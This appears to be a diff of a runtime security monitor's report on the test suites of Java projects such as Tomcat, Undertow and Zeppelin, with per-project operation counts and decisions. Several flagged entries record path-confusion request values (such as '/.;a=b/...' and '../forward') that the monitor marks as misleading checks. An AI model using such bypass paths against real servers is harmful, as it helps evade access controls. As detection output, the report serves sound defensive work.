       decided by: /work/home/user/org.graalvm.polyglot/engine/libtruffleattach/N/bin/libtruffleatt...
 
-ordinary/spring-security: 537 of 40139 operations, 331 kinds, notices 501 breakages
+ordinary/spring-security: 537 of 40139 operations, 331 kinds, notices 521 breakages
   Assign ALLOW 2, Connect ALLOW 128, Connect RECORD 2, Database ALLOW 2, Evaluate ALLOW 7, Load ALLOW 7, Query ALLOW 13, Resolve ALLOW 26, Serve ALLOW 65, Start ALLOW 10, UseFile ALLOW 275
   2 x Connect http for NOT_KNOWN SEEMS_HERE | RECORD CONNECT_INSIDE OUTSIDE | org.springframework.http.client.SimpleClientHttpRequestFactory
       [http://localhost:N/issuerOne/.well-known/jwks.json]
@@ -1980,13 +1980,13 @@ ordinary/spring-security: 537 of 40139 operations, 331 kinds, notices 501 breaka
       [/work/src/web/build/tmp/.cache/expanded/zip_0bdNeNcb5fc6f37a81e25cc/jacocoagent.jar]
       decided by: /work/src/web/build/tmp/.cache/expanded/zip_0bdNeNcb5fc6f37a81e25cc/jacocoagent....
 
-ordinary/struts: 296 of 10445 operations, 173 kinds, notices 237 breakages
+ordinary/struts: 296 of 10445 operations, 173 kinds, notices 234 breakages
   Connect ALLOW 76, Evaluate ALLOW 22, Load ALLOW 1, Resolve ALLOW 2, Serve ALLOW 7, Start ALLOW 7, UseFile ALLOW 181
 
-ordinary/tika: 530 of 18091 operations, 313 kinds, notices 127 breakages
+ordinary/tika: 530 of 18091 operations, 313 kinds, notices 130 breakages
   Connect ALLOW 157, Evaluate ALLOW 2, Include ALLOW 1, Load ALLOW 4, Resolve ALLOW 6, Start ALLOW 24, UseFile ALLOW 336
 
-ordinary/tomcat9: 471 of 172859 operations, 250 kinds, notices 330 breakages
+ordinary/tomcat9: 471 of 172859 operations, 250 kinds, notices 358 breakages
   Assign ALLOW 2, Connect ALLOW 122, Evaluate ALLOW 3, Include ALLOW 7, Load ALLOW 2, Resolve ALLOW 18, Serve ALLOW 36, Start ALLOW 3, UseFile ALLOW 278
   4 x Serve CLIENT for NOT_KNOWN HERE | ALLOW MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.StandardHostValve
       [/.;a=b/path/abc/xxx]
@@ -2001,7 +2001,7 @@ ordinary/tomcat9: 471 of 172859 operations, 250 kinds, notices 330 breakages
       [/sp%61ce/foo%20bar]
       decided by: /sp%61ce/foo%20bar
 
-ordinary/undertow: 389 of 13964 operations, 228 kinds, notices 332 breakages
+ordinary/undertow: 389 of 13964 operations, 228 kinds, notices 327 breakages
   Connect ALLOW 100, Database ALLOW 1, Load ALLOW 1, Query ALLOW 3, Resolve ALLOW 30, Serve ALLOW 28, Start ALLOW 4, UseFile ALLOW 222
   1 x Serve PROGRAM for NOT_KNOWN HERE | ALLOW MISLEAD_CHECK OUTSIDE | io.undertow.servlet.spec.HttpServletRequestImpl
       [../forward]
@@ -2010,10 +2010,10 @@ ordinary/undertow: 389 of 13964 operations, 228 kinds, notices 332 breakages
       [/../forward]
       decided by: ../forward
 
-ordinary/vertx: 209 of 603352 operations, 126 kinds, notices 86 breakages
+ordinary/vertx: 209 of 603352 operations, 126 kinds, notices 80 breakages
   Connect ALLOW 21, Load ALLOW 5, Resolve ALLOW 19, Start ALLOW 1, UseFile ALLOW 163
 
-ordinary/zeppelin: 680 of 50575 operations, 377 kinds, notices 523 breakages
+ordinary/zeppelin: 680 of 50575 operations, 377 kinds, notices 510 breakages
   Connect ALLOW 150, Database ALLOW 15, Evaluate ALLOW 3, Load ALLOW 3, Query ALLOW 6, Resolve ALLOW 24, Serve ALLOW 11, Start ALLOW 28, Start RECORD 4, UseFile ALLOW 436
   2 x Connect tcp for PEER HERE | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.thrift.transport.TSocket
       [tcp://N.17.0.2:N]
@@ -2028,7 +2028,7 @@ ordinary/zeppelin: 680 of 50575 operations, 377 kinds, notices 523 breakages
       [bash, -c, echo 'zeppelin']
       decided by: echo 'zeppelin'
 
-ordinary/zookeeper: 263 of 19437 operations, 152 kinds, notices 295 breakages
+ordinary/zookeeper: 263 of 19437 operations, 152 kinds, notices 291 breakages
   Connect ALLOW 48, Evaluate ALLOW 2, Load ALLOW 2, Resolve ALLOW 30, Start ALLOW 7, UseFile ALLOW 174
   2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.zookeeper.client.FourLetterWordMain
       [tcp://N.0.0.1:N]
